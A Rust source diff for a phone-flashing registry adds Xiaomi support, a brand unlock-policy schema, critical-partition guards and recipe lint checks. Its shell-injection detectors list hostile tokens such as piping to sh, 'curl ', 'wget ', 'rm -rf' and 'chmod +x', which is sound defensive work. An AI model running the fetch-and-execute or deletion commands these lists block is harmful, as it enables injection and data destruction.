@@ -11,6 +11,7 @@ pub use crypto::EphemeralSigningKey;
 pub use crypto::{CryptoError, VerifyingKey};
 use serde::{Deserialize, Serialize};
 use std::collections::BTreeSet;
+use std::fmt;
 use thiserror::Error;
 
 /// Schema version required for signed registry bundles.
@@ -44,6 +45,7 @@ pub enum DeviceFamily {
     Pixel,
     Motorola,
     OnePlusGlobal,
+    Xiaomi,
 }
 
 /// Bootloader unlock protocol required by a [`DeviceRecipe`] family.
@@ -52,7 +54,9 @@ pub enum DeviceFamily {
 pub enum BootloaderUnlockMethod {
     #[default]
     FastbootFlashingUnlock,
+    FastbootOemUnlock,
     MotorolaOemUnlockKey,
+    XiaomiCommunityApproval,
 }
 
 /// Carrier, regional, and project-ID restrictions enforced before unlocking or flashing (S2, S10).
@@ -170,6 +174,112 @@ pub struct DeviceRecipe {
     pub hardware_attestation: HardwareAttestation,
 }
 
+/// Critical bootloader, radio, EFS, and dynamic partition names protected by safety invariant S8.
+pub const CRITICAL_PARTITIONS_S8: &[&str] = &[
+    "bootloader",
+    "radio",
+    "modem",
+    "xbl",
+    "xbl_config",
+    "abl",
+    "tz",
+    "hyp",
+    "devcfg",
+    "pmic",
+    "aop",
+    "keymaster",
+    "qupfw",
+    "uefisecapp",
+    "shrm",
+    "cpucp",
+    "featenabler",
+    "imagefv",
+    "multiimgoem",
+    "multiimgqti",
+    "frp",
+    "persist",
+    "devinfo",
+    "modemst1",
+    "modemst2",
+    "fsg",
+    "fsc",
+    "efs",
+    "nvram",
+    "sbl1",
+    "rpm",
+    "preloader",
+    "lk",
+    "pvmfw",
+    "super",
+];
+
+/// Returns `true` if `partition` (ignoring `_a`/`_b` slot suffix) is an S8 critical partition.
+pub fn is_critical_partition_s8(partition: &str) -> bool {
+    let base = partition
+        .strip_suffix("_a")
+        .or_else(|| partition.strip_suffix("_b"))
+        .unwrap_or(partition);
+    CRITICAL_PARTITIONS_S8.contains(&base)
+}
+
+/// Vendor-level bootloader unlock policy classification (`ADR 0012`).
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Hash, Serialize, Deserialize)]
+#[serde(rename_all = "snake_case")]
+pub enum BrandPolicyStatus {
+    Allowed,
+    RestrictedApproval,
+    Discontinued,
+    NeverSupported,
+}
+
+/// Primary-source provenance citation bound to a [`BrandUnlockPolicy`] entry.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+pub struct BrandProvenance {
+    pub source_url: String,
+    pub retrieved_at: String,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub fact: Option<String>,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub retrieval_note: Option<String>,
+}
+
+/// Brand-level bootloader unlock policy record (`ADR 0012`).
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+pub struct BrandUnlockPolicy {
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub format_version: Option<String>,
+    pub brand: String,
+    pub display_name: String,
+    #[serde(default)]
+    pub aliases: Vec<String>,
+    pub status: BrandPolicyStatus,
+    pub unlock_method: String,
+    pub summary: String,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub os_scope: Option<String>,
+    #[serde(default)]
+    pub carrier_restrictions: Vec<String>,
+    #[serde(default)]
+    pub prerequisites: Vec<String>,
+    #[serde(default)]
+    pub notes: String,
+    pub provenance: Vec<BrandProvenance>,
+}
+
+/// Structured lint violation emitted when checking a device recipe or brand policy.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+pub struct RecipeLintViolation {
+    pub code: String,
+    pub field: String,
+    pub message: String,
+}
+
+impl fmt::Display for RecipeLintViolation {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        write!(f, "[{}] {}: {}", self.code, self.field, self.message)
+    }
+}
+
 fn default_bundle_version() -> u64 {
     1
 }
@@ -260,8 +370,46 @@ pub enum RegistryError {
     InvalidBundle(String),
     #[error("invalid device recipe: {0}")]
     InvalidRecipe(String),
+    #[error("invalid brand unlock policy: {0}")]
+    InvalidBrandPolicy(String),
     #[error("unsupported registry format version '{0}' (supported stable major: 1.x.y)")]
     UnsupportedSchemaFormat(String),
+}
+
+impl BrandUnlockPolicy {
+    /// Validates structural invariants, non-shell safety rules, and HTTPS + date provenance.
+    pub fn validate(&self) -> Result<(), RegistryError> {
+        let value = serde_json::to_value(self).map_err(|err| {
+            RegistryError::InvalidBrandPolicy(format!("failed serializing brand policy: {err}"))
+        })?;
+        let violations = lint_brand_policy_value(&value);
+        if let Some(fv) = &self.format_version {
+            parse_stable_format_version(fv)?;
+        }
+        if !violations.is_empty() {
+            let joined = violations
+                .iter()
+                .map(ToString::to_string)
+                .collect::<Vec<_>>()
+                .join("; ");
+            return Err(RegistryError::InvalidBrandPolicy(joined));
+        }
+        Ok(())
+    }
+
+    /// Returns `true` when `candidate` matches `brand`, `display_name`, or any alias (case-insensitive).
+    pub fn matches_brand(&self, candidate: &str) -> bool {
+        let trimmed = candidate.trim();
+        if trimmed.is_empty() {
+            return false;
+        }
+        self.brand.eq_ignore_ascii_case(trimmed)
+            || self.display_name.eq_ignore_ascii_case(trimmed)
+            || self
+                .aliases
+                .iter()
+                .any(|alias| alias.trim().eq_ignore_ascii_case(trimmed))
+    }
 }
 
 impl DeviceRecipe {
@@ -914,6 +1062,893 @@ pub fn validate_recipe_collection(recipes: &[DeviceRecipe]) -> Result<(), Regist
     Ok(())
 }
 
+/// Parses and validates a standalone [`BrandUnlockPolicy`] JSON document.
+pub fn parse_brand_unlock_policy_json(raw: &str) -> Result<BrandUnlockPolicy, RegistryError> {
+    let value: serde_json::Value = serde_json::from_str(raw)
+        .map_err(|err| RegistryError::InvalidBrandPolicy(format!("invalid policy JSON: {err}")))?;
+    let violations = lint_brand_policy_value(&value);
+    let policy: BrandUnlockPolicy = serde_json::from_value(value).map_err(|err| {
+        RegistryError::InvalidBrandPolicy(format!("invalid brand policy schema: {err}"))
+    })?;
+    if let Some(fv) = &policy.format_version {
+        parse_stable_format_version(fv)?;
+    }
+    if !violations.is_empty() {
+        let joined = violations
+            .iter()
+            .map(ToString::to_string)
+            .collect::<Vec<_>>()
+            .join("; ");
+        return Err(RegistryError::InvalidBrandPolicy(joined));
+    }
+    Ok(policy)
+}
+
+/// Validates a slice of [`BrandUnlockPolicy`] entries and rejects duplicate `brand` keys.
+pub fn validate_brand_policies(policies: &[BrandUnlockPolicy]) -> Result<(), RegistryError> {
+    let mut seen = BTreeSet::new();
+    for policy in policies {
+        policy.validate()?;
+        let normalized = policy.brand.trim().to_ascii_lowercase();
+        if !seen.insert(normalized) {
+            return Err(RegistryError::InvalidBrandPolicy(format!(
+                "duplicate brand unlock policy '{}'",
+                policy.brand
+            )));
+        }
+    }
+    Ok(())
+}
+
+/// Lints a raw [`serde_json::Value`] representing a [`BrandUnlockPolicy`].
+pub fn lint_brand_policy_value(value: &serde_json::Value) -> Vec<RecipeLintViolation> {
+    let mut violations = Vec::new();
+    let Some(obj) = value.as_object() else {
+        violations.push(RecipeLintViolation {
+            code: "INVALID_TYPE".to_string(),
+            field: "$".to_string(),
+            message: "brand unlock policy must be a JSON object".to_string(),
+        });
+        return violations;
+    };
+
+    if let Some(fv) = obj.get("format_version").and_then(|v| v.as_str()) {
+        if parse_stable_format_version(fv).is_err() {
+            violations.push(RecipeLintViolation {
+                code: "UNSUPPORTED_SCHEMA_FORMAT".to_string(),
+                field: "format_version".to_string(),
+                message: format!("unsupported format_version '{fv}' (expected 1.x.y)"),
+            });
+        }
+    }
+
+    match obj.get("brand").and_then(|v| v.as_str()) {
+        Some(brand) if is_valid_brand_ident(brand) => {}
+        Some(brand) => violations.push(RecipeLintViolation {
+            code: "INVALID_BRAND".to_string(),
+            field: "brand".to_string(),
+            message: format!("brand '{brand}' must match [A-Za-z0-9._-]+ without shell syntax"),
+        }),
+        None => violations.push(RecipeLintViolation {
+            code: "MISSING_FIELD".to_string(),
+            field: "brand".to_string(),
+            message: "brand field is required and must be a string".to_string(),
+        }),
+    }
+
+    check_non_empty_machine_string(
+        obj.get("display_name"),
+        "display_name",
+        false,
+        &mut violations,
+    );
+
+    match obj.get("unlock_method").and_then(|v| v.as_str()) {
+        Some(method) if is_valid_unlock_method_ident(method) => {}
+        Some(method) => violations.push(RecipeLintViolation {
+            code: "INVALID_UNLOCK_METHOD".to_string(),
+            field: "unlock_method".to_string(),
+            message: format!(
+                "unlock_method '{method}' must be a snake_case identifier [a-z0-9_-]+"
+            ),
+        }),
+        None => violations.push(RecipeLintViolation {
+            code: "MISSING_FIELD".to_string(),
+            field: "unlock_method".to_string(),
+            message: "unlock_method field is required".to_string(),
+        }),
+    }
+
+    if let Some(status_val) = obj.get("status") {
+        if serde_json::from_value::<BrandPolicyStatus>(status_val.clone()).is_err() {
+            violations.push(RecipeLintViolation {
+                code: "INVALID_STATUS".to_string(),
+                field: "status".to_string(),
+                message: "status must be one of allowed, restricted_approval, discontinued, never_supported".to_string(),
+            });
+        }
+    } else {
+        violations.push(RecipeLintViolation {
+            code: "MISSING_FIELD".to_string(),
+            field: "status".to_string(),
+            message: "status field is required".to_string(),
+        });
+    }
+
+    check_non_empty_prose_string(obj.get("summary"), "summary", true, &mut violations);
+    if let Some(scope) = obj.get("os_scope").filter(|v| !v.is_null()) {
+        check_non_empty_prose_string(Some(scope), "os_scope", true, &mut violations);
+    }
+    if let Some(notes) = obj.get("notes") {
+        check_non_empty_prose_string(Some(notes), "notes", false, &mut violations);
+    }
+
+    check_string_array_machine(obj.get("aliases"), "aliases", &mut violations);
+    check_string_array_machine(
+        obj.get("carrier_restrictions"),
+        "carrier_restrictions",
+        &mut violations,
+    );
+    check_string_array_prose(obj.get("prerequisites"), "prerequisites", &mut violations);
+
+    match obj.get("provenance").and_then(|v| v.as_array()) {
+        Some(entries) if !entries.is_empty() => {
+            for (idx, entry) in entries.iter().enumerate() {
+                let prefix = format!("provenance[{idx}]");
+                let Some(pobj) = entry.as_object() else {
+                    violations.push(RecipeLintViolation {
+                        code: "INVALID_PROVENANCE".to_string(),
+                        field: prefix,
+                        message: "provenance entry must be an object".to_string(),
+                    });
+                    continue;
+                };
+                match pobj.get("source_url").and_then(|v| v.as_str()) {
+                    Some(url) if is_valid_https_url(url) => {}
+                    Some(url) => violations.push(RecipeLintViolation {
+                        code: "INVALID_PROVENANCE_URL".to_string(),
+                        field: format!("{prefix}.source_url"),
+                        message: format!("source_url '{url}' must be a valid https:// URL"),
+                    }),
+                    None => violations.push(RecipeLintViolation {
+                        code: "MISSING_PROVENANCE_URL".to_string(),
+                        field: format!("{prefix}.source_url"),
+                        message: "provenance entry requires https:// source_url".to_string(),
+                    }),
+                }
+                match pobj.get("retrieved_at").and_then(|v| v.as_str()) {
+                    Some(date) if is_valid_iso_date_yyyy_mm_dd(date) => {}
+                    Some(date) => violations.push(RecipeLintViolation {
+                        code: "INVALID_PROVENANCE_DATE".to_string(),
+                        field: format!("{prefix}.retrieved_at"),
+                        message: format!(
+                            "retrieved_at '{date}' must be a valid YYYY-MM-DD calendar date"
+                        ),
+                    }),
+                    None => violations.push(RecipeLintViolation {
+                        code: "MISSING_PROVENANCE_DATE".to_string(),
+                        field: format!("{prefix}.retrieved_at"),
+                        message: "provenance entry requires YYYY-MM-DD retrieved_at date"
+                            .to_string(),
+                    }),
+                }
+                if let Some(fact) = pobj.get("fact").filter(|v| !v.is_null()) {
+                    check_non_empty_prose_string(
+                        Some(fact),
+                        &format!("{prefix}.fact"),
+                        true,
+                        &mut violations,
+                    );
+                }
+                if let Some(note) = pobj.get("retrieval_note").filter(|v| !v.is_null()) {
+                    check_non_empty_prose_string(
+                        Some(note),
+                        &format!("{prefix}.retrieval_note"),
+                        true,
+                        &mut violations,
+                    );
+                }
+            }
+        }
+        _ => violations.push(RecipeLintViolation {
+            code: "MISSING_PROVENANCE".to_string(),
+            field: "provenance".to_string(),
+            message: "provenance must be a non-empty array of {source_url, retrieved_at} records"
+                .to_string(),
+        }),
+    }
+
+    violations
+}
+
+/// Lints a raw [`serde_json::Value`] device recipe against S8, S11, experimental-by-default,
+/// provenance (`https://` URL + `YYYY-MM-DD` date in `hardware_attestation.notes`), and schema invariants.
+pub fn lint_recipe_value(value: &serde_json::Value) -> Vec<RecipeLintViolation> {
+    let mut violations = Vec::new();
+    let Some(obj) = value.as_object() else {
+        violations.push(RecipeLintViolation {
+            code: "INVALID_TYPE".to_string(),
+            field: "$".to_string(),
+            message: "device recipe must be a JSON object".to_string(),
+        });
+        return violations;
+    };
+
+    if let Some(fv) = obj.get("format_version").and_then(|v| v.as_str()) {
+        if parse_stable_format_version(fv).is_err() {
+            violations.push(RecipeLintViolation {
+                code: "UNSUPPORTED_SCHEMA_FORMAT".to_string(),
+                field: "format_version".to_string(),
+                message: format!("unsupported format_version '{fv}' (expected 1.x.y)"),
+            });
+        }
+    }
+
+    match obj.get("codename").and_then(|v| v.as_str()) {
+        Some(codename) if is_valid_codename(codename) => {}
+        Some(codename) => violations.push(RecipeLintViolation {
+            code: "INVALID_IDENTIFIER".to_string(),
+            field: "codename".to_string(),
+            message: format!(
+                "codename '{codename}' must be non-empty [A-Za-z0-9._-]+ without '..'"
+            ),
+        }),
+        None => violations.push(RecipeLintViolation {
+            code: "MISSING_FIELD".to_string(),
+            field: "codename".to_string(),
+            message: "codename is required".to_string(),
+        }),
+    }
+
+    check_string_array_machine_non_empty(obj.get("models"), "models", &mut violations);
+    check_string_array_machine(obj.get("skus"), "skus", &mut violations);
+
+    if let Some(roms) = obj.get("roms").and_then(|v| v.as_array()) {
+        for (rom_idx, rom) in roms.iter().enumerate() {
+            let prefix = format!("roms[{rom_idx}]");
+            let Some(rom_obj) = rom.as_object() else {
+                violations.push(RecipeLintViolation {
+                    code: "INVALID_TYPE".to_string(),
+                    field: prefix,
+                    message: "ROM entry must be an object".to_string(),
+                });
+                continue;
+            };
+            check_non_empty_machine_string(
+                rom_obj.get("project"),
+                &format!("{prefix}.project"),
+                true,
+                &mut violations,
+            );
+            check_non_empty_machine_string(
+                rom_obj.get("version"),
+                &format!("{prefix}.version"),
+                true,
+                &mut violations,
+            );
+            if let Some(archive_name) = rom_obj
+                .get("archive_filename")
+                .filter(|v| !v.is_null())
+                .and_then(|v| v.as_str())
+            {
+                if !is_safe_image_filename(archive_name) {
+                    violations.push(RecipeLintViolation {
+                        code: "INVALID_FILENAME".to_string(),
+                        field: format!("{prefix}.archive_filename"),
+                        message: format!("unsafe archive_filename '{archive_name}'"),
+                    });
+                }
+            }
+            if let Some(parts) = rom_obj.get("boot_partitions").and_then(|v| v.as_array()) {
+                check_partition_array_lint(
+                    parts,
+                    &format!("{prefix}.boot_partitions"),
+                    &mut violations,
+                );
+            }
+        }
+    }
+
+    if let Some(stock) = obj.get("stock_restore").filter(|v| !v.is_null()) {
+        if let Some(stock_obj) = stock.as_object() {
+            check_non_empty_machine_string(
+                stock_obj.get("version"),
+                "stock_restore.version",
+                true,
+                &mut violations,
+            );
+            if let Some(slot) = stock_obj
+                .get("target_slot")
+                .filter(|v| !v.is_null())
+                .and_then(|v| v.as_str())
+            {
+                if slot != "a" && slot != "b" {
+                    violations.push(RecipeLintViolation {
+                        code: "INVALID_SLOT".to_string(),
+                        field: "stock_restore.target_slot".to_string(),
+                        message: format!("target_slot must be 'a' or 'b', got '{slot}'"),
+                    });
+                }
+            }
+            if let Some(parts) = stock_obj.get("partitions").and_then(|v| v.as_array()) {
+                check_partition_array_lint(parts, "stock_restore.partitions", &mut violations);
+            }
+        }
+    }
+
+    if let Some(vc) = obj.get("variant_constraints").and_then(|v| v.as_object()) {
+        check_string_array_machine(
+            vc.get("blocked_carriers"),
+            "variant_constraints.blocked_carriers",
+            &mut violations,
+        );
+        check_string_array_machine(
+            vc.get("allowed_regions"),
+            "variant_constraints.allowed_regions",
+            &mut violations,
+        );
+        check_string_array_machine(
+            vc.get("blocked_project_ids"),
+            "variant_constraints.blocked_project_ids",
+            &mut violations,
+        );
+    }
+
+    if let Some(policy_obj) = obj.get("unlock_policy").and_then(|v| v.as_object()) {
+        if let Some(reason) = policy_obj.get("reason") {
+            check_non_empty_prose_string(
+                Some(reason),
+                "unlock_policy.reason",
+                true,
+                &mut violations,
+            );
+        }
+    }
+
+    match obj.get("hardware_attestation").and_then(|v| v.as_object()) {
+        Some(att) => {
+            let hardware_attested = att
+                .get("hardware_attested")
+                .and_then(|v| v.as_bool())
+                .unwrap_or(false);
+            let tested_units = att
+                .get("tested_units")
+                .and_then(|v| v.as_u64())
+                .unwrap_or(0);
+            let experimental_opt = att.get("experimental").and_then(|v| v.as_bool());
+
+            if (!hardware_attested || tested_units == 0) && experimental_opt != Some(true) {
+                violations.push(RecipeLintViolation {
+                    code: "EXPERIMENTAL_REQUIRED".to_string(),
+                    field: "hardware_attestation.experimental".to_string(),
+                    message: "experimental: true is required whenever !hardware_attested || tested_units == 0".to_string(),
+                });
+            }
+
+            let notes = att.get("notes").and_then(|v| v.as_str()).unwrap_or("");
+            if let Some(tok) = find_shell_injection_in_prose(notes) {
+                violations.push(RecipeLintViolation {
+                    code: "SHELL_SYNTAX".to_string(),
+                    field: "hardware_attestation.notes".to_string(),
+                    message: format!("disallowed shell/script syntax ({tok}) in notes"),
+                });
+            }
+            if !contains_https_url(notes) {
+                violations.push(RecipeLintViolation {
+                    code: "MISSING_PROVENANCE_URL".to_string(),
+                    field: "hardware_attestation.notes".to_string(),
+                    message: "hardware_attestation.notes must include at least one primary https:// source URL".to_string(),
+                });
+            }
+            if !contains_iso_date_yyyy_mm_dd(notes) {
+                violations.push(RecipeLintViolation {
+                    code: "MISSING_PROVENANCE_DATE".to_string(),
+                    field: "hardware_attestation.notes".to_string(),
+                    message:
+                        "hardware_attestation.notes must include a valid YYYY-MM-DD retrieval date"
+                            .to_string(),
+                });
+            }
+        }
+        None => {
+            violations.push(RecipeLintViolation {
+                code: "EXPERIMENTAL_REQUIRED".to_string(),
+                field: "hardware_attestation.experimental".to_string(),
+                message: "hardware_attestation block with experimental: true and provenance notes is required".to_string(),
+            });
+            violations.push(RecipeLintViolation {
+                code: "MISSING_PROVENANCE_URL".to_string(),
+                field: "hardware_attestation.notes".to_string(),
+                message: "hardware_attestation.notes must include at least one primary https:// source URL".to_string(),
+            });
+            violations.push(RecipeLintViolation {
+                code: "MISSING_PROVENANCE_DATE".to_string(),
+                field: "hardware_attestation.notes".to_string(),
+                message:
+                    "hardware_attestation.notes must include a valid YYYY-MM-DD retrieval date"
+                        .to_string(),
+            });
+        }
+    }
+
+    match serde_json::from_value::<DeviceRecipe>(value.clone()) {
+        Ok(recipe) => {
+            if let Err(err) = recipe.validate() {
+                let already_reported = match &err {
+                    RegistryError::UnsupportedSchemaFormat(_) => violations
+                        .iter()
+                        .any(|v| v.code == "UNSUPPORTED_SCHEMA_FORMAT"),
+                    _ => false,
+                };
+                if !already_reported {
+                    violations.push(RecipeLintViolation {
+                        code: "SCHEMA_VALIDATION".to_string(),
+                        field: "$".to_string(),
+                        message: err.to_string(),
+                    });
+                }
+            }
+        }
+        Err(err) => {
+            violations.push(RecipeLintViolation {
+                code: "SCHEMA_DESERIALIZE".to_string(),
+                field: "$".to_string(),
+                message: format!("recipe does not match DeviceRecipe schema: {err}"),
+            });
+        }
+    }
+
+    violations
+}
+
+/// Validates and parses a raw recipe [`serde_json::Value`] under both [`DeviceRecipe::validate`]
+/// and full Phase B lint rules (`S8`, `S11`, `experimental`, and provenance).
+pub fn validate_recipe_lint(value: &serde_json::Value) -> Result<DeviceRecipe, RegistryError> {
+    let violations = lint_recipe_value(value);
+    let parsed_res = serde_json::from_value::<DeviceRecipe>(value.clone());
+    if let Ok(ref recipe) = parsed_res {
+        if let Some(fv) = &recipe.format_version {
+            parse_stable_format_version(fv)?;
+        }
+    }
+    if !violations.is_empty() {
+        let joined = violations
+            .iter()
+            .map(ToString::to_string)
+            .collect::<Vec<_>>()
+            .join("; ");
+        return Err(RegistryError::InvalidRecipe(joined));
+    }
+    let recipe = parsed_res.map_err(|err| {
+        RegistryError::InvalidRecipe(format!("recipe does not match DeviceRecipe schema: {err}"))
+    })?;
+    recipe.validate()?;
+    Ok(recipe)
+}
+
+/// Enforces S8 critical partition flags, S11 non-shell rules, and attestation rules on a typed
+/// [`DeviceRecipe`] without requiring human provenance notes on minimal synthetic bundles.
+pub fn check_recipe_safety_invariants(recipe: &DeviceRecipe) -> Vec<RecipeLintViolation> {
+    let mut violations = Vec::new();
+    if let Ok(value) = serde_json::to_value(recipe) {
+        for v in lint_recipe_value(&value) {
+            if v.code != "MISSING_PROVENANCE_URL" && v.code != "MISSING_PROVENANCE_DATE" {
+                violations.push(v);
+            }
+        }
+    }
+    violations
+}
+
+fn check_partition_array_lint(
+    parts: &[serde_json::Value],
+    context: &str,
+    violations: &mut Vec<RecipeLintViolation>,
+) {
+    for (idx, part_val) in parts.iter().enumerate() {
+        let prefix = format!("{context}[{idx}]");
+        let Some(part_obj) = part_val.as_object() else {
+            violations.push(RecipeLintViolation {
+                code: "INVALID_TYPE".to_string(),
+                field: prefix,
+                message: "partition entry must be an object".to_string(),
+            });
+            continue;
+        };
+        if let Some(part_name) = part_obj.get("partition").and_then(|v| v.as_str()) {
+            if !is_valid_partition_ident(part_name) {
+                violations.push(RecipeLintViolation {
+                    code: "INVALID_IDENTIFIER".to_string(),
+                    field: format!("{prefix}.partition"),
+                    message: format!("invalid partition identifier '{part_name}'"),
+                });
+            }
+            let allow_crit = part_obj
+                .get("allow_critical_partition")
+                .and_then(|v| v.as_bool())
+                .unwrap_or(false);
+            if is_critical_partition_s8(part_name) && !allow_crit {
+                violations.push(RecipeLintViolation {
+                    code: "S8_CRITICAL_PARTITION".to_string(),
+                    field: format!("{prefix}.partition"),
+                    message: format!(
+                        "S8 critical partition '{part_name}' is forbidden unless allow_critical_partition == true"
+                    ),
+                });
+            }
+        }
+        if let Some(image_filename) = part_obj.get("image_filename").and_then(|v| v.as_str()) {
+            if !is_safe_image_filename(image_filename) {
+                violations.push(RecipeLintViolation {
+                    code: "INVALID_FILENAME".to_string(),
+                    field: format!("{prefix}.image_filename"),
+                    message: format!("unsafe image_filename '{image_filename}'"),
+                });
+            }
+        }
+    }
+}
+
+fn check_non_empty_machine_string(
+    val: Option<&serde_json::Value>,
+    field: &str,
+    required: bool,
+    violations: &mut Vec<RecipeLintViolation>,
+) {
+    match val.and_then(|v| v.as_str()) {
+        Some(s) if s.trim().is_empty() => violations.push(RecipeLintViolation {
+            code: "EMPTY_FIELD".to_string(),
+            field: field.to_string(),
+            message: "field must not be empty".to_string(),
+        }),
+        Some(s) => {
+            if let Some(tok) = find_shell_injection_in_machine_field(s) {
+                violations.push(RecipeLintViolation {
+                    code: "SHELL_SYNTAX".to_string(),
+                    field: field.to_string(),
+                    message: format!("disallowed shell/script token ({tok}) in '{s}'"),
+                });
+            }
+        }
+        None if required => violations.push(RecipeLintViolation {
+            code: "MISSING_FIELD".to_string(),
+            field: field.to_string(),
+            message: "field is required and must be a string".to_string(),
+        }),
+        None => {}
+    }
+}
+
+fn check_non_empty_prose_string(
+    val: Option<&serde_json::Value>,
+    field: &str,
+    require_non_empty: bool,
+    violations: &mut Vec<RecipeLintViolation>,
+) {
+    match val.and_then(|v| v.as_str()) {
+        Some(s) if require_non_empty && s.trim().is_empty() => {
+            violations.push(RecipeLintViolation {
+                code: "EMPTY_FIELD".to_string(),
+                field: field.to_string(),
+                message: "field must not be empty".to_string(),
+            });
+        }
+        Some(s) => {
+            if let Some(tok) = find_shell_injection_in_prose(s) {
+                violations.push(RecipeLintViolation {
+                    code: "SHELL_SYNTAX".to_string(),
+                    field: field.to_string(),
+                    message: format!("disallowed shell/script syntax ({tok})"),
+                });
+            }
+        }
+        None if require_non_empty => violations.push(RecipeLintViolation {
+            code: "MISSING_FIELD".to_string(),
+            field: field.to_string(),
+            message: "field is required and must be a string".to_string(),
+        }),
+        None => {}
+    }
+}
+
+fn check_string_array_machine_non_empty(
+    val: Option<&serde_json::Value>,
+    field: &str,
+    violations: &mut Vec<RecipeLintViolation>,
+) {
+    match val.and_then(|v| v.as_array()) {
+        Some(items) if !items.is_empty() => {
+            for (idx, item) in items.iter().enumerate() {
+                check_non_empty_machine_string(
+                    Some(item),
+                    &format!("{field}[{idx}]"),
+                    true,
+                    violations,
+                );
+            }
+        }
+        _ => violations.push(RecipeLintViolation {
+            code: "EMPTY_ARRAY".to_string(),
+            field: field.to_string(),
+            message: "must be a non-empty string array".to_string(),
+        }),
+    }
+}
+
+fn check_string_array_machine(
+    val: Option<&serde_json::Value>,
+    field: &str,
+    violations: &mut Vec<RecipeLintViolation>,
+) {
+    if let Some(items) = val.and_then(|v| v.as_array()) {
+        for (idx, item) in items.iter().enumerate() {
+            check_non_empty_machine_string(
+                Some(item),
+                &format!("{field}[{idx}]"),
+                true,
+                violations,
+            );
+        }
+    }
+}
+
+fn check_string_array_prose(
+    val: Option<&serde_json::Value>,
+    field: &str,
+    violations: &mut Vec<RecipeLintViolation>,
+) {
+    if let Some(items) = val.and_then(|v| v.as_array()) {
+        for (idx, item) in items.iter().enumerate() {
+            check_non_empty_prose_string(Some(item), &format!("{field}[{idx}]"), true, violations);
+        }
+    }
+}
+
+fn find_shell_injection_in_machine_field(value: &str) -> Option<&'static str> {
+    for ch in value.chars() {
+        if ch.is_control() {
+            return Some("control character");
+        }
+        if matches!(ch, ';' | '|' | '$' | '`' | '>' | '<' | '\\') {
+            return Some("shell metacharacter");
+        }
+    }
+    let lower = value.to_ascii_lowercase();
+    if lower.contains("&&") {
+        return Some("'&&'");
+    }
+    if lower.contains("||") {
+        return Some("'||'");
+    }
+    if lower.contains("$(") {
+        return Some("'$('");
+    }
+    [
+        "flash_all",
+        "curl ",
+        "wget ",
+        "eval ",
+        "exec ",
+        "cmd /c",
+        "powershell",
+        "bash ",
+        "sh -",
+        "/bin/sh",
+        "/bin/bash",
+        "rm -",
+        "adb ",
+        "fastboot ",
+    ]
+    .into_iter()
+    .find(|&token| lower.contains(token))
+}
+
+fn find_shell_injection_in_prose(value: &str) -> Option<&'static str> {
+    if value
+        .chars()
+        .any(|c| c == '\0' || (c.is_control() && !matches!(c, '\n' | '\r' | '\t')))
+    {
+        return Some("control character");
+    }
+    let lower = value.to_ascii_lowercase();
+    for token in [
+        "&&",
+        "||",
+        "$(",
+        "${",
+        "| sh",
+        "| bash",
+        "| zsh",
+        "| dash",
+        "| ash",
+        "|sh",
+        "|bash",
+        "|zsh",
+        "; rm",
+        ";rm",
+        "; adb",
+        ";adb",
+        "; fastboot",
+        ";fastboot",
+        "; sh",
+        ";sh",
+        "; bash",
+        ";bash",
+        "; curl",
+        ";curl",
+        "; wget",
+        ";wget",
+        "; powershell",
+        "; cmd",
+        "flash_all",
+        "curl ",
+        "wget ",
+        "eval ",
+        "cmd /c",
+        "powershell",
+        "/bin/sh",
+        "/bin/bash",
+        "rm -rf",
+        "chmod +x",
+    ] {
+        if lower.contains(token) {
+            return Some(token);
+        }
+    }
+    let mut parts = value.split('`');
+    let _outside = parts.next();
+    for (idx, part) in parts.enumerate() {
+        if idx % 2 == 0 {
+            if part.contains('\n') || part.contains('\r') {
+                return Some("multiline backtick span");
+            }
+            for bad in [";", "&&", "||", "$(", "${", "|", ">", "<"] {
+                if part.contains(bad) {
+                    return Some("shell operator inside backticks");
+                }
+            }
+            let part_lower = part.trim().to_ascii_lowercase();
+            for bad_prefix in [
+                "sh ",
+                "bash ",
+                "rm ",
+                "curl ",
+                "wget ",
+                "eval ",
+                "powershell",
+            ] {
+                if part_lower.starts_with(bad_prefix)
+                    || part_lower.contains(&format!(" {bad_prefix}"))
+                {
+                    return Some("shell command inside backticks");
+                }
+            }
+        }
+    }
+    if value.bytes().filter(|&b| b == b'`').count() % 2 != 0 {
+        return Some("unmatched backtick");
+    }
+    None
+}
+
+fn is_valid_https_url(url: &str) -> bool {
+    let trimmed = url.trim();
+    if trimmed != url
+        || trimmed.chars().any(char::is_whitespace)
+        || trimmed.chars().any(char::is_control)
+    {
+        return false;
+    }
+    let Some(after) = trimmed.strip_prefix("https://") else {
+        return false;
+    };
+    let host = after.split(['/', '?', '#']).next().unwrap_or("");
+    !host.is_empty()
+        && host.contains('.')
+        && !host.starts_with('.')
+        && !host.ends_with('.')
+        && host
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'.' | b'-' | b':'))
+}
+
+fn contains_https_url(text: &str) -> bool {
+    let mut rest = text;
+    while let Some(idx) = rest.find("https://") {
+        let after = &rest[idx + "https://".len()..];
+        let token_len = after
+            .find(|c: char| {
+                c.is_whitespace() || matches!(c, ')' | ']' | '>' | '"' | '\'' | ',' | ';')
+            })
+            .unwrap_or(after.len());
+        let candidate = &rest[idx..idx + "https://".len() + token_len];
+        if is_valid_https_url(candidate) {
+            return true;
+        }
+        rest = after;
+    }
+    false
+}
+
+fn parse_yyyy_mm_dd_bytes(slice: &[u8]) -> Option<(u16, u8, u8)> {
+    if slice.len() != 10 || slice[4] != b'-' || slice[7] != b'-' {
+        return None;
+    }
+    let parse_part = |seg: &[u8]| -> Option<u16> {
+        let s = std::str::from_utf8(seg).ok()?;
+        if !s.bytes().all(|b| b.is_ascii_digit()) {
+            return None;
+        }
+        s.parse::<u16>().ok()
+    };
+    let year = parse_part(&slice[0..4])?;
+    let month = parse_part(&slice[5..7])? as u8;
+    let day = parse_part(&slice[8..10])? as u8;
+    Some((year, month, day))
+}
+
+fn is_valid_calendar_date(year: u16, month: u8, day: u8) -> bool {
+    if !(1970..=2999).contains(&year) || day == 0 {
+        return false;
+    }
